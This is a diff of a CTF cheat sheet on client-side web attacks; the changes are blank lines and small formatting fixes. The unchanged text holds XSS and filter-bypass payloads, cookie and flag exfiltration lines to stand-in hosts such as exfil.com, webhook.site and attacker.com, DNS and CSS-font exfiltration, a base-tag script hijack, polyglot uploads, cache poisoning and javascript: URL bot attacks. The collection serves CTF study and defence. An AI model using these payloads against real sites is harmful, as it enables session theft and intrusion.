@@ -1,6 +1,7 @@
 # CTF Web - Client-Side Attacks
 
 ## Table of Contents
+
 - [XSS Payloads](#xss-payloads)
   - [Basic](#basic)
   - [Cookie Exfiltration](#cookie-exfiltration)
@@ -42,6 +43,7 @@
 ## XSS Payloads
 
 ### Basic
+
 ```html
 <script>alert(1)</script>
 <img src=x onerror=alert(1)>
@@ -51,12 +53,14 @@
 ```
 
 ### Cookie Exfiltration
+
 ```html
 <script>fetch('https://exfil.com/?c='+document.cookie)</script>
 <img src=x onerror="fetch('https://exfil.com/?c='+document.cookie)">
 ```
 
 ### Filter Bypass
+
 ```html
 <ScRiPt>alert(1)</ScRiPt>           <!-- Case mixing -->
 <script>alert`1`</script>           <!-- Template literal -->
@@ -65,6 +69,7 @@
 ```
 
 ### Hex/Unicode Bypass
+
 - Hex encoding: `\x3cscript\x3e`
 - HTML entities: `&#60;script&#62;`
 
@@ -79,7 +84,7 @@ Exploit: POST directly to `/api/autosave` with XSS payload.
 
 ## JavaScript String Replace Exploitation
 
-`.replace()` special patterns: `$\`` = content BEFORE match, `$'` = content AFTER match
+`.replace()` special patterns: `$\`` = content BEFORE match,`$'` = content AFTER match
 Payload: `<img src="abc$\`<img src=x onerror=alert(1)>">`
 
 ---
@@ -87,6 +92,7 @@ Payload: `<img src="abc$\`<img src=x onerror=alert(1)>">`
 ## Client-Side Path Traversal (CSPT)
 
 Frontend JS uses URL param in fetch without validation:
+
 ```javascript
 const profileId = urlParams.get("id");
 fetch("/log/" + profileId, { method: "POST", body: JSON.stringify({...}) });
@@ -101,6 +107,7 @@ Parameter pollution: `/user/profile?id=1&id=../admin/addAdmin` (backend uses fir
 ## Cache Poisoning
 
 CDN/cache keys only on URL:
+
 ```python
 requests.get(f"{TARGET}/search?query=harmless", data=f"query=<script>evil()</script>")
 # All visitors to /search?query=harmless get XSS
@@ -111,6 +118,7 @@ requests.get(f"{TARGET}/search?query=harmless", data=f"query=<script>evil()</scr
 ## Hidden DOM Elements
 
 Proof/flag in `display: none`, `visibility: hidden`, `opacity: 0`, or off-screen elements:
+
 ```javascript
 document.querySelectorAll('[style*="display: none"], [hidden]')
   .forEach(el => console.log(el.id, el.textContent));
@@ -128,6 +136,7 @@ document.querySelectorAll('*').forEach(el => {
 ## React-Controlled Input Programmatic Filling
 
 React ignores direct `.value` assignment. Use native setter + events:
+
 ```javascript
 const input = document.querySelector('input[placeholder="SDG{...}"]');
 const nativeSetter = Object.getOwnPropertyDescriptor(
@@ -143,6 +152,7 @@ Works for React, Vue, Angular. Essential for automated form filling via DevTools
 ---
 
 ## Magic Link + Redirect Chain XSS
+
 ```javascript
 // /magic/:token?redirect=/edit/<xss_post_id>
 // Sets auth cookies, then redirects to attacker-controlled XSS page
@@ -151,6 +161,7 @@ Works for React, Vue, Angular. Essential for automated form filling via DevTools
 ---
 
 ## Content-Type via File Extension
+
 ```javascript
 // @fastify/static determines Content-Type from extension
 noteId = '<img src=x onerror="alert(1)">.html'
@@ -164,6 +175,7 @@ noteId = '<img src=x onerror="alert(1)">.html'
 **Pattern:** jQuery's `$()` selector sink combined with `location.hash` source and `hashchange` event handler. Modern jQuery patches block direct `$(location.hash)` HTML injection, but iframe-triggered hashchange bypasses it.
 
 **Vulnerable pattern:**
+
 ```javascript
 $(window).on('hashchange', function() {
     var element = $(location.hash);
@@ -172,6 +184,7 @@ $(window).on('hashchange', function() {
 ```
 
 **Exploit via iframe:** Trigger hashchange without direct user interaction by loading the target in an iframe, then modifying the hash via `onload`:
+
 ```html
 <iframe src="https://vulnerable.com/#"
   onload="this.src+='<img src=x onerror=print()>'">
@@ -187,6 +200,7 @@ $(window).on('hashchange', function() {
 ## Shadow DOM XSS
 
 **Closed Shadow DOM exfiltration (Pragyan 2026):** Wrap `attachShadow` in a Proxy to capture shadow root references:
+
 ```javascript
 var _r, _o = Element.prototype.attachShadow;
 Element.prototype.attachShadow = new Proxy(_o, {
@@ -198,6 +212,7 @@ Element.prototype.attachShadow = new Proxy(_o, {
 **Indirect eval scope escape:** `(0,eval)('code')` escapes `with(document)` scope restrictions.
 
 **Payload smuggling via avatar URL:** Encode full JS payload in avatar URL after fixed prefix, extract with `avatar.slice(N)`:
+
 ```html
 <svg/onload=(0,eval)('eval(avatar.slice(24))')>
 ```
@@ -211,6 +226,7 @@ Element.prototype.attachShadow = new Proxy(_o, {
 **MIME type confusion (Pragyan 2026):** CDN/server checks for `.jpeg` but not `.jpg` → serves `.jpg` as `text/html` → HTML in JPEG polyglot executes as page.
 
 **Form-based DOM clobbering:**
+
 ```html
 <form id="config"><input name="canAdminVerify" value="1"></form>
 <!-- Makes window.config.canAdminVerify truthy, bypassing JS checks -->
@@ -223,6 +239,7 @@ Element.prototype.attachShadow = new Proxy(_o, {
 **Cache proxy desync (Pragyan 2026):** When a caching TCP proxy returns cached responses without consuming request bodies, leftover bytes are parsed as the next request.
 
 **Cookie theft pattern:**
+
 1. Create cached resource (e.g., blog post)
 2. Send request with cached URL + appended incomplete POST (large Content-Length, partial body)
 3. Cache proxy returns cached response, doesn't consume POST body
@@ -258,6 +275,7 @@ curl -s https://target/article | grep -i "flag\|CTF{"
 ```
 
 **Alternative approaches:**
+
 - View page source in browser (Ctrl+U)
 - Browser DevTools → delete the overlay element
 - Disable JavaScript in browser settings
@@ -275,6 +293,7 @@ curl -s https://target/article | grep -i "flag\|CTF{"
 **Pattern (Metadata Meyham):** File upload accepts JPEG, serves uploaded files with permissive MIME type. Admin bot visits reported files.
 
 **Attack:** Create a JPEG+HTML polyglot — valid JPEG header followed by HTML/JS payload:
+
 ```python
 from PIL import Image
 import io
@@ -308,6 +327,7 @@ polyglot = jpeg_data + b'\n' + html_payload.encode()
 ```
 
 **PoW bypass:** Many CTF report endpoints require SHA-256 proof-of-work:
+
 ```python
 import hashlib
 nonce = 0
@@ -319,6 +339,7 @@ while True:
 ```
 
 **Exfiltration methods (ranked by reliability):**
+
 1. **Self-upload:** Fetch `/admin`, upload result as filename → check `/files` for new uploads
 2. **Webhook:** `fetch('https://webhook.site/ID?flag='+data)` — may be blocked by CSP
 3. **DNS exfil:** `new Image().src = 'http://'+btoa(flag)+'.attacker.com'` — bypasses most CSP
@@ -330,6 +351,7 @@ while True:
 ## JSFuck Decoding
 
 **Pattern (JShit, PascalCTF 2026):** Page source contains JSFuck (`[]()!+` only). Decode by removing trailing `()()` and calling `.toString()` in Node.js:
+
 ```javascript
 const code = fs.readFileSync('jsfuck.js', 'utf8');
 // Remove last () to get function object instead of executing
@@ -344,6 +366,7 @@ console.log(func.toString());  // Reveals original code with hardcoded flag
 **Pattern (Mirror Temple):** Admin bot navigates to user-supplied URL, validates with `new URL()` which only checks syntax — not protocol scheme. `javascript:` URLs pass validation and execute arbitrary JS in the bot's authenticated context.
 
 **Vulnerable validation:**
+
 ```javascript
 try {
   new URL(targetUrl)   // Accepts javascript:, data:, file:, etc.
@@ -354,6 +377,7 @@ await page.goto(targetUrl, { waitUntil: "domcontentloaded" })
 ```
 
 **Exploit:**
+
 ```bash
 # 1. Create authenticated session (bot requires valid cookie)
 curl -i -X POST 'https://target/postcard-from-nyc' \
@@ -371,6 +395,7 @@ curl -X POST 'https://target/report' \
 **Why CSP/SRI don't help (B-Side variant):** The B-Side adds inlined CSS, SRI integrity hashes on scripts, and strict CSP. None of these matter because `javascript:` URLs execute in a **navigation context** — the bot navigates to the JS URL directly, not injecting into an existing page. The CSP of the target page is irrelevant since the JS runs before any page loads.
 
 **Fix:**
+
 ```javascript
 const u = new URL(targetUrl)
 if (!['http:', 'https:'].includes(u.protocol)) {
@@ -395,6 +420,7 @@ if (!['http:', 'https:'].includes(u.protocol)) {
 ### Step 1 — Redirect bot via meta refresh (CSP bypass)
 
 When CSP blocks inline scripts, use HTML injection with `<meta>` redirect:
+
 ```bash
 curl -b cookies.txt "http://TARGET/api/chat/send" \
   -X POST -H "Content-Type: application/json" \
@@ -469,16 +495,19 @@ python3 -m http.server 8888
 **Pattern (demolition):** Server-side sanitizer (Flask regex `<\s*/?\s*script`) only matches ASCII. A second processing layer (Go `strings.EqualFold`) applies Unicode case folding, which canonicalizes `ſ` (U+017F, Latin Long S) to `s`.
 
 **Payload:**
+
 ```html
 <ſcript>location='https://webhook.site/ID?c='+document.cookie</ſcript>
 ```
 
 **How it works:**
+
 1. Flask regex checks for `<script` — `<ſcript` does not match (ſ ≠ s in ASCII regex)
 2. Go's `strings.EqualFold` canonicalizes `ſ` → `s`, treating `<ſcript>` as `<script>`
 3. Frontend inserts via `innerHTML` — browser parses the now-valid script tag
 
 **Other Unicode folding pairs for bypass:**
+
 - `ſ` (U+017F) → `s` / `S`
 - `ı` (U+0131) → `i` / `I`
 - `ﬁ` (U+FB01) → `fi`
@@ -493,15 +522,17 @@ python3 -m http.server 8888
 **Pattern (larpin):** Exfiltrate inline script content (e.g., `window.__USER_CONFIG__`) via CSS injection without JavaScript execution. Uses custom font glyph widths and CSS container queries as an oracle.
 
 **Technique:**
+
 1. **Target selection** — CSS selector targets inline script: `script:not([src]):has(+script[src*='purify'])`
 2. **Custom font** — Each character glyph has a unique advance width: `width = (char_index + 1) * 1536` font units
 3. **Container query oracle** — Wrapping element uses `container-type: inline-size`. Container queries match specific width ranges to trigger background-image requests:
+
 ```css
 @container (min-width: 150px) and (max-width: 160px) {
   .probe { background: url('https://attacker.com/?char=a&pos=0'); }
 }
 ```
-4. **Per-character probing** — Iterate positions, each probe narrows to one character based on measured width
+1. **Per-character probing** — Iterate positions, each probe narrows to one character based on measured width
 
 **Key insight:** CSS container queries (no JavaScript needed) combined with custom font metrics create a pixel-perfect oracle for text content. Works even under strict CSP that blocks all scripts.
 
@@ -512,12 +543,14 @@ python3 -m http.server 8888
 **Pattern (minegamble):** CSP allows `cdnjs.cloudflare.com` scripts. Hyperscript (`_hyperscript`) processes `_=` attributes client-side after HTML sanitization, enabling post-sanitization code execution.
 
 **Payload:**
+
 ```html
 <script src="https://cdnjs.cloudflare.com/ajax/libs/hyperscript/0.9.12/hyperscript.min.js"></script>
 <div _="on load fetch '/api/ticket' then put document.cookie into its body"></div>
 ```
 
 **How it works:**
+
 1. HTML passes sanitizer (no inline script, no event handlers)
 2. Hyperscript library loads from CDN (allowed by CSP)
 3. Hyperscript scans DOM for `_=` attributes and executes them as behavioral directives
@@ -532,6 +565,7 @@ python3 -m http.server 8888
 **Pattern (svfgp):** Server checks `secret.startsWith(candidate)` where verification involves expensive PBKDF2 (3M iterations). Mismatches return fast; matches run the full KDF, creating a measurable timing difference.
 
 **Exfiltration via postMessage:**
+
 1. Open target page in a popup
 2. For each character position, probe all candidates (`a-z0-9_}`)
 3. Measure round-trip time via `postMessage` / response timing
@@ -560,6 +594,7 @@ async function probeChar(known, candidates) {
 **Pattern:** Application builds request URLs client-side with an HMAC parameter. The secret key is hardcoded in obfuscated JavaScript.
 
 **Attack steps:**
+
 1. Deobfuscate client-side JS (jsbeautifier.org or browser DevTools pretty-print)
 2. Locate the signing function and extract the hardcoded secret
 3. Use the leaked function directly in browser console to forge valid signatures for arbitrary requests
@@ -582,7 +617,7 @@ var forgedUrl = "/load?p=index.php&s=" + calcSHA1("index.php" + "Ace in the Hole
 
 ## Terminal Control Character Obfuscation (SECCON 2015)
 
-Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08 ` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
+Server responses may hide data using ASCII backspace (0x08) characters. The terminal renders `S\x08` as a space (overwrites 'S'), making the flag invisible in normal display. Extract by reading raw bytes:
 
 ```python
 import socket
@@ -629,12 +664,15 @@ Deploy with `gcloud functions deploy serveIt --runtime python39 --trigger-http -
 **Pattern (web-tutorial-2):** CSP uses `script-src 'nonce-xxx'` to restrict script execution to nonced scripts. However, the CSP is missing the `base-uri` directive. If you can inject HTML before a nonced script that loads from a relative URL, inject a `<base>` tag to redirect the relative URL to your server.
 
 **Vulnerable CSP:**
+
 ```text
 Content-Security-Policy: script-src 'nonce-abc123'; default-src 'self'
 ```
+
 Notice: no `base-uri` directive.
 
 **Vulnerable page HTML:**
+
 ```html
 <!-- Attacker injects here via stored XSS, parameter injection, etc. -->
 <base href="https://attacker.com/">
@@ -643,12 +681,14 @@ Notice: no `base-uri` directive.
 ```
 
 **How it works:**
+
 1. The `<base href="https://attacker.com/">` tag changes the base URL for all relative URLs on the page
 2. When the browser encounters `<script nonce="abc123" src="test.js">`, it resolves `test.js` relative to the new base → `https://attacker.com/test.js`
 3. The script has a valid nonce, so CSP allows it
 4. The script loads from the attacker's server, executing arbitrary JavaScript
 
 **Exploit setup:**
+
 ```python
 # Host malicious test.js on attacker server
 # test.js content:
@@ -660,6 +700,7 @@ fetch('/api/flag')
 ```
 
 **Injection payload:**
+
 ```html
 <base href="https://attacker.com/">
 ```
